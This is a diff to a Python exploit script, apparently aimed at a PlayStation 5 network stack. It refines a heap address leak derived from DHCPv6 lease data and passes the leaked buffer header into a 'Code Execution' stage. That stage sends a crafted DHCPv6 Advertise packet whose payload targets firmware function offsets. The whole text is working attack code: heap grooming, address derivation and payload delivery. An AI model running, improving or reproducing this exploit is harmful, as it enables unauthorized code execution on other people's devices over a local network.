@@ -562,18 +562,18 @@ def derive_N(addr, pref, valid, fw):
                   f'picked buf_hdr=0x{buf_hdr:x} (dist=0x{candidates[0][1]:x})')
         vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}'
                f'  (buf_hdr=0x{buf_hdr:x})')
-        return N
+        return N, buf_hdr
 
     vprint(f'  [LEAK] REJECT: no candidate produced valid N '
            f'(bk=0x{bk:x} fd=0x{fd:x})')
-    return None
+    return None, 0
 
 
 # ─── Exchange 2: Code Execution ───────────────────────────────────
 
-def craft_exploit(N, txid, cid, iaid, message, fw):
+def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw):
     TMR6 = N + fw['timer_mgr']
-    BUF  = N + fw['buf_recv']
+    BUF  = N + actual_buf_hdr + 0x28
     DISP = N + fw['dispatcher']
     FUNC = N + fw['sendnotif']
     STRUCT_PTR = BUF + DS_OFF
@@ -795,7 +795,7 @@ def main():
             send_pkt(sock, cycle_pkt, rs, ifidx)
             continue
 
-        N = derive_N(addr, pref, valid, fw)
+        N, actual_buf_hdr = derive_N(addr, pref, valid, fw)
         if N is None:
             print(f'[!] Leak rejected — sending short Reply to cycle heap state')
             vprint(f'  [HEAP] Replying with 1s lease to free/realloc PS5 buffers')
@@ -824,7 +824,7 @@ def main():
         return 1
 
     # ── Exchange 2: Code Execution ─────────────────────────────────
-    print(f'\n[*] Preparing exploit payload (N=0x{N:x})...')
+    print(f'\n[*] Preparing exploit payload (N=0x{N:x}, buf=N+0x{actual_buf_hdr + 0x28:x})...')
 
     for attempt in range(8):
         if attempt == 2:
@@ -843,7 +843,7 @@ def main():
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
         print(f'[+] Got Solicit from {src}')
 
-        pkt = craft_exploit(N, txid, cid, iaid, args.message, fw)
+        pkt = craft_exploit(N, actual_buf_hdr, txid, cid, iaid, args.message, fw)
         vprint(f'  [SEND] Exploit Advertise ({len(pkt)}B) to {src}')
         vprint(f'  [SEND] Payload targets: timer_mgr=N+0x{fw["timer_mgr"]:x}, '
                f'dispatcher=N+0x{fw["dispatcher"]:x}, '
